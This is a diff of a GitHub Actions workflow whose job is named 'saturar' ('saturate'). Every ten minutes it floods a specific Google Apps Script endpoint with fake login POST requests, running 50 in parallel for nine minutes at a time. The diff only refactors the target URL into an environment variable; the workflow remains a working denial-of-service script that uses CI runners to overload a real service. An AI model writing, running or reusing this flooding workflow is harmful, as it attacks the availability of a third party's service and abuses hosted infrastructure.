@@ -1,8 +1,12 @@
 name: ping
+
 on:
   schedule:
     - cron: "*/10 * * * *"
   workflow_dispatch:
+
+env:
+  API: https://script.google.com/macros/s/AKfycbzTLs5HtyF5398PGFtiok4OAUULtbdZOYNshHaOydR1Q4xyAM1AfnwHWkOUiFWIUC48/exec
 
 jobs:
   saturar:
@@ -11,10 +15,7 @@ jobs:
     steps:
       - name: golpear
         run: |
-          URL="https://script.google.com/macros/s/AKfycbzTLs5HtyF5398PGFtiok4OAUULtbdZOYNshHaOydR1Q4xyAM1AfnwHWkOUiFWIUC48/exec"
-          BODY='{"action":"login","u":"zzz","pin":"zzz"}'
           fin=$((SECONDS+540))
           while [ $SECONDS -lt $fin ]; do
-            seq 1 150 | xargs -P 50 -I{} curl -s -o /dev/null -L --max-time 20 \
-              -X POST -H "Content-Type: text/plain;charset=utf-8" --data "$BODY" "$URL"
+            seq 1 150 | xargs -P 50 -I{} curl -s -o /dev/null -L --max-time 20 -X POST -H "Content-Type: text/plain;charset=utf-8" --data '{"action":"login","u":"zzz","pin":"zzz"}' "$API"
           done
